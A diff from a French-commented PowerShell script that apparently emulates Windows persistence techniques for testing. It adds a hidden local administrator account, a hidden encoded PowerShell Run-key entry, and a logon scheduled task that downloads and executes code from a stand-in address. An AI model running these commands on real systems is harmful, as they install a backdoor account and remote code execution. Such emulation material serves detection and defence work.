@@ -82,7 +82,9 @@ $mdp = ConvertTo-SecureString 'Nx-Essai-2026!' -AsPlainText -Force
 New-LocalUser support2 -Password $mdp | Out-Null
 Add-LocalGroupMember -SID S-1-5-32-544 -Member support2
 Noter 'Programme caché au démarrage de la session'
-Set-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' MajService 'powershell.exe -w hidden -nop -enc SQBFAFgA'
+$run = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
+if (-not (Test-Path $run)) { New-Item $run -Force | Out-Null }
+Set-ItemProperty $run MajService 'powershell.exe -w hidden -nop -enc SQBFAFgA'
 Noter 'Tâche planifiée'
 Register-ScheduledTask MajEssai -Trigger (New-ScheduledTaskTrigger -AtLogOn) -Action (New-ScheduledTaskAction -Execute powershell.exe -Argument "-w hidden -nop -c ""iex(New-Object Net.WebClient).DownloadString('http://192.0.2.7/a')""") -Force | Out-Null
 Noter 'Nouveau service'
